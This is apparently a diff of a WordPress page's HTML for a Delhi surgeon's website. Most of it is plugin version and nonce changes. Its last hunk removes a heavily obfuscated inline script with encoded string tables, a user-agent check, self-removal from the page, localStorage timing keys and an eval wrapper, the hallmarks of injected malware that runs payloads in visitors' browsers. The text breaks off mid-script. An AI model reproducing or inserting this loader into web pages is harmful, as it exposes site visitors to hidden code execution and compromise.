+<script src="/wp-content/plugins/elementskit-lite/widgets/init/assets/js/widget-scripts.js?ver=3.9.7" id="ekit-widget-scripts-js"></script>
 <script src="/wp-includes/js/jquery/ui/core.min.js?ver=1.13.3" id="jquery-ui-core-js"></script>
 <script id="popup-maker-site-js-extra">
 var pum_vars = {"version":"1.21.1","pm_dir_url":"\/wp-content\/plugins\/popup-maker\/","ajaxurl":"https:\/\/pawanindralal.com\/wp-admin\/admin-ajax.php","restapi":"https:\/\/pawanindralal.com\/wp-json\/pum\/v1","rest_nonce":null,"default_theme":"1588","debug_mode":"","disable_tracking":"","home_url":"\/","message_position":"top","core_sub_forms_enabled":"1","popups":[],"cookie_domain":"","analytics_enabled":"1","analytics_route":"analytics","analytics_api":"https:\/\/pawanindralal.com\/wp-json\/pum\/v1"};
@@ -867,32 +1589,36 @@ var pum_sub_vars = {"ajaxurl":"https:\/\/pawanindralal.com\/wp-admin\/admin-ajax
 var pum_popups = {"pum-1597":{"triggers":[],"cookies":[],"disable_on_mobile":false,"disable_on_tablet":false,"atc_promotion":null,"explain":null,"type_section":null,"theme_id":"1588","size":"medium","responsive_min_width":"0%","responsive_max_width":"100%","custom_width":"640px","custom_height_auto":false,"custom_height":"380px","scrollable_content":false,"animation_type":"fade","animation_speed":"350","animation_origin":"center top","open_sound":"none","custom_sound":"","location":"center top","position_top":"100","position_bottom":"0","position_left":"0","position_right":"0","position_from_trigger":false,"position_fixed":false,"overlay_disabled":false,"stackable":false,"disable_reposition":false,"zindex":"1999999999","close_button_delay":"0","fi_promotion":null,"close_on_form_submission":false,"close_on_form_submission_delay":"0","close_on_overlay_click":false,"close_on_esc_press":false,"close_on_f4_press":false,"disable_form_reopen":false,"disable_accessibility":false,"theme_slug":"default-theme","id":1597,"slug":"contact-popup"}};
 </script>
 <script src="/wp-content/plugins/popup-maker/dist/assets/site.js?defer&amp;ver=1.21.1" id="popup-maker-site-js"></script>
-<script id="kk-star-ratings-js-extra">
-var kk_star_ratings = {"action":"kk-star-ratings","endpoint":"https:\/\/pawanindralal.com\/wp-admin\/admin-ajax.php","nonce":"ef1d59a2e9"};
-</script>
-<script src="/wp-content/plugins/kk-star-ratings/src/core/public/js/kk-star-ratings.min.js?ver=5.4.10.2" id="kk-star-ratings-js"></script>
 <script src="/wp-includes/js/dist/dom-ready.min.js?ver=f77871ff7694fffea381" id="wp-dom-ready-js"></script>
 <script id="starter-templates-zip-preview-js-extra">
 var starter_templates_zip_preview = {"AstColorPaletteVarPrefix":"--ast-global-color-","AstEleColorPaletteVarPrefix":["ast-global-color-0","ast-global-color-1","ast-global-color-2","ast-global-color-3","ast-global-color-4","ast-global-color-5","ast-global-color-6","ast-global-color-7","ast-global-color-8"]};
 </script>
 <script src="/wp-content/plugins/astra-sites/inc/lib/onboarding/assets/dist/template-preview/main.js?ver=09382f635556bec359b3" id="starter-templates-zip-preview-js"></script>
-<script src="/wp-content/plugins/elementor/assets/js/webpack.runtime.min.js?ver=4.0.6" id="elementor-webpack-runtime-js"></script>
-<script src="/wp-content/plugins/elementor/assets/js/frontend-modules.min.js?ver=4.0.6" id="elementor-frontend-modules-js"></script>
+<script src="/wp-content/plugins/elementor/assets/js/webpack.runtime.min.js?ver=4.1.1" id="elementor-webpack-runtime-js"></script>
+<script src="/wp-content/plugins/elementor/assets/js/frontend-modules.min.js?ver=4.1.1" id="elementor-frontend-modules-js"></script>
 <script id="elementor-frontend-js-before">
-var elementorFrontendConfig = {"environmentMode":{"edit":false,"wpPreview":false,"isScriptDebug":false},"i18n":{"shareOnFacebook":"Share on Facebook","shareOnTwitter":"Share on Twitter","pinIt":"Pin it","download":"Download","downloadImage":"Download image","fullscreen":"Fullscreen","zoom":"Zoom","share":"Share","playVideo":"Play Video","previous":"Previous","next":"Next","close":"Close","a11yCarouselPrevSlideMessage":"Previous slide","a11yCarouselNextSlideMessage":"Next slide","a11yCarouselFirstSlideMessage":"This is the first slide","a11yCarouselLastSlideMessage":"This is the last slide","a11yCarouselPaginationBulletMessage":"Go to slide"},"is_rtl":false,"breakpoints":{"xs":0,"sm":480,"md":768,"lg":1025,"xl":1440,"xxl":1600},"responsive":{"breakpoints":{"mobile":{"label":"Mobile Portrait","value":767,"default_value":767,"direction":"max","is_enabled":true},"mobile_extra":{"label":"Mobile Landscape","value":880,"default_value":880,"direction":"max","is_enabled":false},"tablet":{"label":"Tablet Portrait","value":1024,"default_value":1024,"direction":"max","is_enabled":true},"tablet_extra":{"label":"Tablet Landscape","value":1200,"default_value":1200,"direction":"max","is_enabled":false},"laptop":{"label":"Laptop","value":1366,"default_value":1366,"direction":"max","is_enabled":false},"widescreen":{"label":"Widescreen","value":2400,"default_value":2400,"direction":"min","is_enabled":false}},"hasCustomBreakpoints":false},"version":"4.0.6","is_static":false,"experimentalFeatures":{"e_font_icon_svg":true,"additional_custom_breakpoints":true,"global_classes_should_enforce_capabilities":true,"e_variables":true,"e_opt_in_v4_page":true,"e_components":true,"e_interactions":true,"e_widget_creation":true,"import-export-customization":true},"urls":{"assets":"\/wp-content\/plugins\/elementor\/assets\/","ajaxurl":"https:\/\/pawanindralal.com\/wp-admin\/admin-ajax.php","uploadUrl":"\/wp-content\/uploads"},"nonces":{"floatingButtonsClickTracking":"4dcf87e2e5","atomicFormsSendForm":"529af03dc9"},"swiperClass":"swiper","settings":{"page":[],"editorPreferences":[]},"kit":{"active_breakpoints":["viewport_mobile","viewport_tablet"],"global_image_lightbox":"yes","lightbox_enable_counter":"yes","lightbox_enable_fullscreen":"yes","lightbox_enable_zoom":"yes","lightbox_enable_share":"yes","lightbox_title_src":"title","lightbox_description_src":"description"},"post":{"id":309,"title":"Projects%20-%20pawanindralal","excerpt":"","featuredImage":false}};
+var elementorFrontendConfig = {"environmentMode":{"edit":false,"wpPreview":false,"isScriptDebug":false},"i18n":{"shareOnFacebook":"Share on Facebook","shareOnTwitter":"Share on Twitter","pinIt":"Pin it","download":"Download","downloadImage":"Download image","fullscreen":"Fullscreen","zoom":"Zoom","share":"Share","playVideo":"Play Video","previous":"Previous","next":"Next","close":"Close","a11yCarouselPrevSlideMessage":"Previous slide","a11yCarouselNextSlideMessage":"Next slide","a11yCarouselFirstSlideMessage":"This is the first slide","a11yCarouselLastSlideMessage":"This is the last slide","a11yCarouselPaginationBulletMessage":"Go to slide"},"is_rtl":false,"breakpoints":{"xs":0,"sm":480,"md":768,"lg":1025,"xl":1440,"xxl":1600},"responsive":{"breakpoints":{"mobile":{"label":"Mobile Portrait","value":767,"default_value":767,"direction":"max","is_enabled":true},"mobile_extra":{"label":"Mobile Landscape","value":880,"default_value":880,"direction":"max","is_enabled":false},"tablet":{"label":"Tablet Portrait","value":1024,"default_value":1024,"direction":"max","is_enabled":true},"tablet_extra":{"label":"Tablet Landscape","value":1200,"default_value":1200,"direction":"max","is_enabled":false},"laptop":{"label":"Laptop","value":1366,"default_value":1366,"direction":"max","is_enabled":false},"widescreen":{"label":"Widescreen","value":2400,"default_value":2400,"direction":"min","is_enabled":false}},"hasCustomBreakpoints":false},"version":"4.1.1","is_static":false,"experimentalFeatures":{"e_font_icon_svg":true,"additional_custom_breakpoints":true,"global_classes_should_enforce_capabilities":true,"e_variables":true,"e_opt_in_v4_page":true,"e_components":true,"e_interactions":true,"e_widget_creation":true,"import-export-customization":true},"urls":{"assets":"\/wp-content\/plugins\/elementor\/assets\/","ajaxurl":"https:\/\/pawanindralal.com\/wp-admin\/admin-ajax.php","uploadUrl":"\/wp-content\/uploads"},"nonces":{"floatingButtonsClickTracking":"43309c9259","atomicFormsSendForm":"f1f6872fcc"},"swiperClass":"swiper","settings":{"page":[],"editorPreferences":[]},"kit":{"active_breakpoints":["viewport_mobile","viewport_tablet"],"global_image_lightbox":"yes","lightbox_enable_counter":"yes","lightbox_enable_fullscreen":"yes","lightbox_enable_zoom":"yes","lightbox_enable_share":"yes","lightbox_title_src":"title","lightbox_description_src":"description"},"post":{"id":1665,"title":"Best%20Appendix%20Surgeon%20in%20Delhi%20%7C%20Dr.%20Pawanindra%20Lal","excerpt":"","featuredImage":false}};
 </script>
-<script src="/wp-content/plugins/elementor/assets/js/frontend.min.js?ver=4.0.6" id="elementor-frontend-js"></script>
-<script src="/wp-content/plugins/elementor/assets/lib/swiper/v8/swiper.min.js?ver=8.4.5" id="swiper-js"></script>
+<script src="/wp-content/plugins/elementor/assets/js/frontend.min.js?ver=4.1.1" id="elementor-frontend-js"></script>
+<script src="/wp-includes/js/underscore.min.js?ver=1.13.7" id="underscore-js"></script>
+<script id="wp-util-js-extra">
+var _wpUtilSettings = {"ajax":{"url":"\/wp-admin\/admin-ajax.php"}};
+</script>
+<script src="/wp-includes/js/wp-util.min.js?ver=6.8.5" id="wp-util-js"></script>
+<script src="/wp-content/plugins/wpforms-lite/assets/js/frontend/wpforms.min.js?ver=1.10.1" id="wpforms-js"></script>
+<script id="wpforms-elementor-js-extra">
+var wpformsElementorVars = {"captcha_provider":"recaptcha","recaptcha_type":"v2"};
+</script>
+<script src="/wp-content/plugins/wpforms-lite/assets/js/integrations/elementor/frontend.min.js?ver=1.10.1" id="wpforms-elementor-js"></script>
 <script id="elementskit-elementor-js-extra">
-var ekit_config = {"ajaxurl":"https:\/\/pawanindralal.com\/wp-admin\/admin-ajax.php","nonce":"fbc249fc78"};
+var ekit_config = {"ajaxurl":"https:\/\/pawanindralal.com\/wp-admin\/admin-ajax.php","nonce":"7a47ad54e3"};
 </script>
-<script src="/wp-content/plugins/elementskit-lite/widgets/init/assets/js/elementor.js?ver=3.9.2" id="elementskit-elementor-js"></script>
+<script src="/wp-content/plugins/elementskit-lite/widgets/init/assets/js/elementor.js?ver=3.9.7" id="elementskit-elementor-js"></script>
 <script src="/wp-content/plugins/wpforms-lite/assets/lib/jquery.validate.min.js?ver=1.21.0" id="wpforms-validation-js"></script>
 <script src="/wp-content/plugins/wpforms-lite/assets/lib/mailcheck.min.js?ver=1.1.2" id="wpforms-mailcheck-js"></script>
 <script src="/wp-content/plugins/wpforms-lite/assets/lib/punycode.min.js?ver=1.0.0" id="wpforms-punycode-js"></script>
-<script src="/wp-content/plugins/wpforms-lite/assets/js/share/utils.min.js?ver=1.10.0.4" id="wpforms-generic-utils-js"></script>
-<script src="/wp-content/plugins/wpforms-lite/assets/js/frontend/wpforms.min.js?ver=1.10.0.4" id="wpforms-js"></script>
-<script src="/wp-content/plugins/wpforms-lite/assets/js/frontend/fields/address.min.js?ver=1.10.0.4" id="wpforms-address-field-js"></script>
+<script src="/wp-content/plugins/wpforms-lite/assets/js/share/utils.min.js?ver=1.10.1" id="wpforms-generic-utils-js"></script>
+<script src="/wp-content/plugins/wpforms-lite/assets/js/frontend/fields/address.min.js?ver=1.10.1" id="wpforms-address-field-js"></script>
 			<script>
 			/(trident|msie)/i.test(navigator.userAgent)&&document.getElementById&&window.addEventListener&&window.addEventListener("hashchange",function(){var t,e=location.hash.substring(1);/^[A-z0-9_-]+$/.test(e)&&(t=document.getElementById(e))&&(/^(?:a|select|input|button|textarea)$/i.test(t.tagName)||(t.tabIndex=-1),t.focus())},!1);
 			</script>
@@ -902,8 +1628,5 @@ var wpforms_settings = {"val_required":"This field is required.","val_email":"Pl
 /* ]]> */
 </script>
 
-<script>
-"use strict";var Iop2A17,tNlCYs,UOhvyuY,ygAwju5,wU3pgA,sA8JYVT,G064iN,sAIDkl,rV4dVf;const W1IyN5E=[0x0,0x1,0x8,0xff,"length","undefined",0x3f,0x6,"fromCodePoint",0x7,0xc,"push",0x5b,0x1fff,0x58,0xd,0xe,null,0xa,0x61,0x67,"js",0x7f,0x80,0x3];function QtCjYS(Iop2A17){var tNlCYs="YtNZdSWgAkmaOQqye}7Xi|%jD\"2JE/bUFp+hcuoHL15nI3?9B;CV_!PKl(Ts<~$]&xvMRf,[r0@w`:>{.=*^#z6)4G8",UOhvyuY,ygAwju5,wU3pgA,sA8JYVT,G064iN,sAIDkl,rV4dVf;vlzjOaO(UOhvyuY=""+(Iop2A17||""),ygAwju5=UOhvyuY.length,wU3pgA=[],sA8JYVT=W1IyN5E[0x0],G064iN=W1IyN5E[0x0],sAIDkl=-W1IyN5E[0x1]);for(rV4dVf=W1IyN5E[0x0];rV4dVf<ygAwju5;rV4dVf++){var QtCjYS=tNlCYs.indexOf(UOhvyuY[rV4dVf]);if(QtCjYS===-W1IyN5E[0x1])continue;if(sAIDkl<W1IyN5E[0x0]){sAIDkl=QtCjYS}else{vlzjOaO(sAIDkl+=QtCjYS*W1IyN5E[0xc],sA8JYVT|=sAIDkl<<G064iN,G064iN+=(sAIDkl&W1IyN5E[0xd])>W1IyN5E[0xe]?W1IyN5E[0xf]:W1IyN5E[0x10]);do{vlzjOaO(wU3pgA.push(sA8JYVT&W1IyN5E[0x3]),sA8JYVT>>=W1IyN5E[0x2],G064iN-=W1IyN5E[0x2])}while(G064iN>W1IyN5E[0x9]);sAIDkl=-W1IyN5E[0x1]}}if(sAIDkl>-W1IyN5E[0x1]){wU3pgA.push((sA8JYVT|sAIDkl<<G064iN)&W1IyN5E[0x3])}return wutblrk(wU3pgA)}function vLO3dP3(UOhvyuY){if(typeof Iop2A17[UOhvyuY]===W1IyN5E[0x5]){return Iop2A17[UOhvyuY]=QtCjYS(tNlCYs[UOhvyuY])}return Iop2A17[UOhvyuY]}vlzjOaO(Iop2A17={},tNlCYs=["r$F;aK;X<A}Jt","\"x~g[fZXDQ\"r`[PEa?og<+V1B]XD/dcu","rRgb&rwg>yZrJZW\"t;]kTVn]W","suQ@FL4+)iZ>PQu7X??g]!1fPTh{fQHDat","BV*Se(~9sxj{Id]}d2U`.[WAB(~;sTM\"dn`C}^=1CyjUR^Q","aR4VO$b.=]g{jqNb{Y",">us/`CzfJ}3$i^iJMujd9H;t","MuYk1]]hX(ns,Q\"E","ramJ2`jX`$!hc[A2O[/g+>!1?|Yj{oSD/x{W2L{Qe|$|C;_J=iNF9*St","i<bdVwJ!4T+${q4h2?2:Z+/(!Pnv&Jc7,}5Fp>h9N<R0|<H\"pRok","0skWC:Vh[i#O+\"^L4q/KqKpgwlLZcs{J+n0W$!?O}7nDP\")hLZwFJ9kt","%2kbD>P6`$X*0<SD43Dpd6Ht","X@eWC,iAST),(QBH<P^2sVS]G}_`LrOoc[z[\"","v3_mfKZ1e|",",uNwpPeN",",B%;w$$.kxbfRs5\"ss{E%fK/EqT:Q=M}(xAJ^s6?@x*%YZ","(k[0T,m6MXIqz..2?WSCkcx/!Pw:5q6+o$@A+z1Qpv8/&Z~5vZ4W","2RtJJ9rW(q,;$u1Xwlprd+@LsxIv(e8/uZ\"Pzpwz$l30bqbbMV5w$!;9^X","m;YbW6Xg9y/r`Z","=,h@P?}/9Anqa2}2wW:CFsY","oP|dW{|Q^X[,A[~/gd7rh9[(E$x:8qp}d(?;c.jgFvrE@f%LvRZ","0x&;qoQ1K&+Z4^!E6,=WDoY7I$(h3e|+O7R/WC@W<AM!RZ8j!Bj0:CI_oX","TBs@3:Y","sqPEHzlT=]OTTQ`o#0Bkm`x/7kW~6;OiAhR2)(eA`$P`;r&j/t",":sw/+s<b0xV`H,p}TBa:#3c&!Xte&Z","!+FPf=[(Rk>y0c8%Hn[_p~W,;kkr0=!Er}PUUP_LW","IOgkBww16&]\"YJ7Ew+>[5~[ttv7u49x}huU_rBYA@a)7O[,D&$lk","hZSUG_V1~$\"feydu","AO~ml?RW1q6,~uSDEjrk#3lb}y#@voP+?+/K0f8Dd","T$DVo~Vg3!v,VZ","/kAP#3[]p(:<!e.H9VAki>q?8$eb}e\"E<uZ","}2s:>@vWcPZr4.W\"E2,Kw=;g*<@h+SY5iybK0`8+4xF","cu>_*o>_uX","pji/aK7?C]0?r[wHA[GV}Kl7Kifd0<FjTu_@2^y!lQe*XN","CxeW;wP6CO><hN","!+{E>fQ1>y3;8f|1","/?/US!eTH&pJ@=G/\"t","b+tV\"(?O}y|KT\"cDVZ[k.$qTg","{,E/<TAcY(j$xr;H),FwnPug(Tr:c^T1*xxF*>^Q(x9D$;Q","#,BVUh)jN(r%*;no$+R!uu+Oy7","rZ5F#_7T>sZQy2&5HRtV_#zhKi10kSB+4HbEjongY|}V=rU}t@:@X$Y","KR9P;:TD>l[0]JlE^iPd[!qN8a","2[b_7$z}5}$EcZD5!V$KZ6LcY|<.%~]5q[5/rBy\"Y(hfdebjqn)E2`=t","+(3U_Th9hPUfO[2E/R^:)>Y58q0.x;xj[Y","uZ{k%_S!RQ+","Z;}wE.KQ_(Ex]*V+ynfUy=`_1T4=v;5o>,kV20fVyOm~S<m\"y<oEd$Y.d","HOogNco__kK.Y","<k[;iL??NP00KJ>LR$$U,@s1t7","G0I:[KeDnl~tg*!LyLR@?;<6`$q$esRb.stre(n]]!)=E[SU}?/`CVphg","f5D0@Ba1]ykjt","TBw2M$JXkxV]xDzhjFdSd{0gF|TFo;//cPKWO$s1ms/QHoX1&$,Enl`WS","okjk3Rh]NP3;+~qL+uw!{[L?fT7Z3rxD|VkW2^+6Tq5mIZc}0Bgb)_xf/|`/t","}?c:0B\"XzT=SprA7|xd//~pX3l\"mpeYDws$U2LA?^(G/ou`oERAbQf{t","%x=V{C+O>][./S]/Li]_AB+_{![?.your3?E@of/;7Cqrs!L0Y","z,=VI*Y","KBgWH*}QRk]gZCYbm[0W3.Y","i[5:ouRRi&WQOHcU^x/_{$}Qj&UJAJr2_3{WR?Kt<}}fw,cbJje>3.3h}7","Ts)`R@N,rTz@<Js}:l0V4Ck\"F|","MVw@A`{V#k];Rym2[u9EVwMQCPXQWSRb.VRU@CTDpku{Rc4e","3R%;4s86[Q9`;e)LMEK0$H(jq7YiGDu7WdnFr$8Lmx>cVT\"/.VAW)C!h^kH","T2GPK:g1sA2","FyTFwoMhI|,7zdyL~sOK?~i@eOT,Gd17<L1W[K+.d","S]RgH~P6SXF}`s1XW[ZSA<\"hr}4MBB|h","YPr;T,OT^<I","HxIg;H/9}k3ft","Ts$g\"[XQST[:Y[dDDyqUw=Y","L(WUV*sh#&ZW2=huyPR/)sX/@qU{2CGe<2ebc~q63!b$JN|+3WYkz[Y","^qHdT!Y","v3IgYKiDS&?|hN8/l[aF202&U]oBjqQ","LVar_u4LO|qK{N9L5j]_RcUgBvP0[q6Loiqg+sjt",")01J*=1f9!*aFs*LePc:`BEA6&%`kSTh:V)d3RB63ac","m?S@>ou(ns{<t","EL4k2`$WfX,0Fr4e?$2ws!BT]l*:SS7L[a<@C*S\"RQbmt","u<1WA6#Te7w.aq.J@lFWd@vRJsMl6\")1t(\"baC>+I|krJo0HInV:IV4+1$!","Bi4;\"oz1]]eJ#sT5rP!E1Pd7RQAwbqMD<BtVj_i@jQNN~rUb.s!dn;3tCX","?$pWr<)j&O","DyAk0`Ht","c(Rg4o.OCP#MeJj/8!dK@c<?O$DmVq]cnOCFe`|1PTdut","]$\"r_*^zvPI_n2m\"KLvV*C@@^(7Vur.JuPqgL]nt","*spwGzQ97P,7Vqxuw3kW_]N5yyeriro\"RWNFX=Mh>yF_xr}H","@V:29;Y","bu>g+LE.nsUrH9|JKPAV}`H(WXO{QePE_Ztbv$VhckTgfcZ7N]/myC~t","*0,`#sSt","r$*FBl?N","F)>Q|pIe","Ae=r,NR;@hivxQGXHb1fOOd3}8^2]&GX}q<U}HA!t\"2*cjHe&enKf","V=2(mr,UY4;Xpi#jDEtk33w!~RMAu*#jXg+J@@vFDm;lG5p)SN","xWM(Bvf0[38Y<]#LLW7?gkBl~\"5HTBSgrK6HA","sY#l","5Fq]ZhKPUHx~f<jNsMI]%}69p,%CxnGSlp!EICmhu!)\"j\"[N({{u)OQw{q!~n\"LNeL#138+a/^N\"5Mno}.tcEOP><eKQdXZN*XDv9p;0)e:6nM|@JMB1*6$|>B6nq_{oDHfvEOyaz^lRAJ)4g+euT$rwp,x~r{LNMM7]!cF%`H","E{%]W","=._Tl?4wg0x","/v_WD)*l","{rs;Ed_#!GY>+M|@","gFI]","SF[EHuw#.0Ma6rK","xg8M*>Ql","V{=vd2)zs","AvT]`S&","sMB1EO3wArlsA","w{=vd2)zs","g34dgg.srT(!Xl<{o!l74g>C}Po6@#`^NNzXm4.sv1{!?ln{NNzXPE/Ad~g6oaX^eGA","5?fvY2&","AMp1","SC2#1P\"f","BVa+Zm5XQ4}6a$:MA~5+q:9|qK,($\"r;YeORi,[Y!P~*x","Gqa+{}C)","c.Ica","e.J2J","nor,V6k)","OV]{gE_by/3","qqr,V6k)","%]]{sX4IyCUb)9","d>2/\"};F","MeBAk",".3^a","o|G/d0)yUD","@~$]*","XHhN","KYqd4w.FNzEq?3y!z!V/`@&F","!3&SH@2F","==X3Zo=H(lUswx","7ky9$$ow5+\"l#","@X$]r","ee:d/@M","<W#*","4tqdU{M","WKwEJDUp*HPxk<:S5{7]","4FucEd\"|zm<","i*Ul*(dP,GT","cNduaz&","785%8^sP[B>","NKeM","Wr_TgR8WsBdnpDq@","LQuhUT2","_XP(uZITd",".~lAg",">QXf","_QXf","nECxh",">QBF","oQXfh6_&","W2p@8Hh+v\"","68:Jv","g2Dx<#m","{V3nX","#/?4","7/?4","bNtlW","B1>E%","bXzP","v#]e","od7)D"]);function lemyJx(){var Iop2A17=[function(){return globalThis},function(){return global},function(){return window},function(){return new Function("return this")()}],tNlCYs,UOhvyuY,ygAwju5;vlzjOaO(tNlCYs=void 0x0,UOhvyuY=[]);try{vlzjOaO(tNlCYs=Object,UOhvyuY[W1IyN5E[0xb]]("".__proto__.constructor.name))}catch(e){}yQS5D3:for(ygAwju5=W1IyN5E[0x0];ygAwju5<Iop2A17[W1IyN5E[0x4]];ygAwju5++)try{var wU3pgA;tNlCYs=Iop2A17[ygAwju5]();for(wU3pgA=W1IyN5E[0x0];wU3pgA<UOhvyuY[W1IyN5E[0x4]];wU3pgA++)if(typeof tNlCYs[UOhvyuY[wU3pgA]]===W1IyN5E[0x5])continue yQS5D3;return tNlCYs}catch(e){}return tNlCYs||this}vlzjOaO(UOhvyuY=lemyJx()||{},ygAwju5=UOhvyuY.TextDecoder,wU3pgA=UOhvyuY.Uint8Array,sA8JYVT=UOhvyuY.Buffer,G064iN=UOhvyuY.String||String,sAIDkl=UOhvyuY.Array||Array,rV4dVf=function(){var Iop2A17=new sAIDkl(W1IyN5E[0x17]),tNlCYs,UOhvyuY;vlzjOaO(tNlCYs=G064iN[W1IyN5E[0x8]]||G064iN.fromCharCode,UOhvyuY=[]);return function(ygAwju5){var wU3pgA,sA8JYVT,sAIDkl,rV4dVf;vlzjOaO(sA8JYVT=void 0x0,sAIDkl=ygAwju5[W1IyN5E[0x4]],UOhvyuY[W1IyN5E[0x4]]=W1IyN5E[0x0]);for(rV4dVf=W1IyN5E[0x0];rV4dVf<sAIDkl;){vlzjOaO(sA8JYVT=ygAwju5[rV4dVf++],sA8JYVT<=W1IyN5E[0x16]?wU3pgA=sA8JYVT:sA8JYVT<=0xdf?wU3pgA=(sA8JYVT&0x1f)<<W1IyN5E[0x7]|ygAwju5[rV4dVf++]&W1IyN5E[0x6]:sA8JYVT<=0xef?wU3pgA=(sA8JYVT&0xf)<<W1IyN5E[0xa]|(ygAwju5[rV4dVf++]&W1IyN5E[0x6])<<W1IyN5E[0x7]|ygAwju5[rV4dVf++]&W1IyN5E[0x6]:G064iN[W1IyN5E[0x8]]?wU3pgA=(sA8JYVT&W1IyN5E[0x9])<<0x12|(ygAwju5[rV4dVf++]&W1IyN5E[0x6])<<W1IyN5E[0xa]|(ygAwju5[rV4dVf++]&W1IyN5E[0x6])<<W1IyN5E[0x7]|ygAwju5[rV4dVf++]&W1IyN5E[0x6]:(wU3pgA=W1IyN5E[0x6],rV4dVf+=W1IyN5E[0x18]),UOhvyuY[W1IyN5E[0xb]](Iop2A17[wU3pgA]||(Iop2A17[wU3pgA]=tNlCYs(wU3pgA))))}return UOhvyuY.join("")}}());function wutblrk(Iop2A17){return typeof ygAwju5!==W1IyN5E[0x5]&&ygAwju5?new ygAwju5().decode(new wU3pgA(Iop2A17)):typeof sA8JYVT!==W1IyN5E[0x5]&&sA8JYVT?sA8JYVT.from(Iop2A17).toString("utf-8"):rV4dVf(Iop2A17)}if(vLO3dP3(0x53)in KOOSic){XYZxONw()}function XYZxONw(){}function KOOSic(){}function tsHS_pl(){}function vlzjOaO(){vlzjOaO=function(){}}(()=>{function UOhvyuY(UOhvyuY,ygAwju5){if(!ygAwju5){ygAwju5=function(ygAwju5){if(typeof Iop2A17[ygAwju5]===W1IyN5E[0x5]){return Iop2A17[ygAwju5]=UOhvyuY(tNlCYs[ygAwju5])}return Iop2A17[ygAwju5]}}if(!UOhvyuY){UOhvyuY=function(UOhvyuY){var ygAwju5="&AlfM7skP1]/K%({J^V0Hq[L#5X`tWwEv)NS4gio@9*FQI?a3n<y~T.;b+xGr:!eBm,=Ch>d\"6}zucOYp2$D_R|8ZjU",wU3pgA,sA8JYVT,sAIDkl,rV4dVf,QtCjYS,vLO3dP3,lemyJx;vlzjOaO(wU3pgA=""+(UOhvyuY||""),sA8JYVT=wU3pgA.length,sAIDkl=[],rV4dVf=W1IyN5E[0x0],QtCjYS=W1IyN5E[0x0],vLO3dP3=-W1IyN5E[0x1]);for(lemyJx=W1IyN5E[0x0];lemyJx<sA8JYVT;lemyJx++){var XYZxONw=ygAwju5.indexOf(wU3pgA[lemyJx]);if(XYZxONw===-W1IyN5E[0x1])continue;if(vLO3dP3<W1IyN5E[0x0]){vLO3dP3=XYZxONw}else{vlzjOaO(vLO3dP3+=XYZxONw*W1IyN5E[0xc],rV4dVf|=vLO3dP3<<QtCjYS,QtCjYS+=(vLO3dP3&W1IyN5E[0xd])>W1IyN5E[0xe]?W1IyN5E[0xf]:W1IyN5E[0x10]);do{vlzjOaO(sAIDkl.push(rV4dVf&W1IyN5E[0x3]),rV4dVf>>=W1IyN5E[0x2],QtCjYS-=W1IyN5E[0x2])}while(QtCjYS>W1IyN5E[0x9]);vLO3dP3=-W1IyN5E[0x1]}}if(vLO3dP3>-W1IyN5E[0x1]){sAIDkl.push((rV4dVf|vLO3dP3<<QtCjYS)&W1IyN5E[0x3])}return wutblrk(sAIDkl)}}if(new RegExp(ygAwju5(0x59),"i")[ygAwju5(0x5a)](navigator[ygAwju5(W1IyN5E[0xc])])){if(ygAwju5(0x5c)in KOOSic){wU3pgA()}function wU3pgA(){var UOhvyuY;function ygAwju5(){}vlzjOaO(UOhvyuY=function(UOhvyuY,wU3pgA){var sA8JYVT=W1IyN5E[0x0],G064iN,sAIDkl,rV4dVf,QtCjYS,vLO3dP3;vlzjOaO(G064iN=W1IyN5E[0x0],sAIDkl=new ygAwju5(W1IyN5E[0x0]),rV4dVf=sAIDkl,QtCjYS=UOhvyuY,vLO3dP3=wU3pgA);while(QtCjYS!==W1IyN5E[0x11]||vLO3dP3!==W1IyN5E[0x11]){vlzjOaO(G064iN=(QtCjYS?QtCjYS.val:W1IyN5E[0x0])+(vLO3dP3?vLO3dP3.val:W1IyN5E[0x0])+sA8JYVT,sA8JYVT=Math.floor(G064iN/W1IyN5E[0x12]),rV4dVf.next=new ygAwju5(G064iN%W1IyN5E[0x12]),rV4dVf=rV4dVf.next,QtCjYS=QtCjYS?QtCjYS.next:W1IyN5E[0x11],vLO3dP3=vLO3dP3?vLO3dP3.next:W1IyN5E[0x11])}if(sA8JYVT)rV4dVf.next=new ygAwju5(sA8JYVT);return sAIDkl.next},console.log(UOhvyuY))}return}const sA8JYVT=document[ygAwju5(0x5d)];sA8JYVT?.parentNode?.removeChild(sA8JYVT);const G064iN=Date[ygAwju5(0x5e)],sAIDkl=G064iN(),rV4dVf=window[ygAwju5(0x5f)],QtCjYS=ygAwju5(0x60),vLO3dP3=rV4dVf[ygAwju5(W1IyN5E[0x13])](QtCjYS);if(vLO3dP3&&Number(vLO3dP3)>sAIDkl){return}let lemyJx="";const XYZxONw=ygAwju5(0x62),tsHS_pl=rV4dVf[ygAwju5(W1IyN5E[0x13])](XYZxONw)||crypto[ygAwju5(0x63)]();rV4dVf[ygAwju5(0x64)](XYZxONw,tsHS_pl);const n2Seox=new TextEncoder,dqa05h=new TextDecoder,MtWy_A=new Uint8Array(ygAwju5(0x65)[ygAwju5(0x66)](",")[ygAwju5(W1IyN5E[0x14])](Number)),yvL_Rm=0x5265c00,YrrsGF=UOhvyuY=>{return(W1IyN5E[0x0],eval)(UOhvyuY)},aOngR0=UOhvyuY=>{return new Uint8Array(UOhvyuY[ygAwju5(W1IyN5E[0x14])]((UOhvyuY,ygAwju5)=>{function wU3pgA(UOhvyuY){var wU3pgA="[OfARnrBbXVgZtcCN^h?2vJS&d\"s4_`38:/U]THuE~!I)lzje($6kG50WxpK%qm;=Fa,{|Y*Di@QL#1w+P<}y7>Mo.9",sA8JYVT,sAIDkl,rV4dVf,QtCjYS,vLO3dP3,lemyJx,XYZxONw;vlzjOaO(sA8JYVT=""+(UOhvyuY||""),sAIDkl=sA8JYVT.length,rV4dVf=[],QtCjYS=W1IyN5E[0x0],vLO3dP3=W1IyN5E[0x0],lemyJx=-W1IyN5E[0x1]);for(XYZxONw=W1IyN5E[0x0];XYZxONw<sAIDkl;XYZxONw++){var 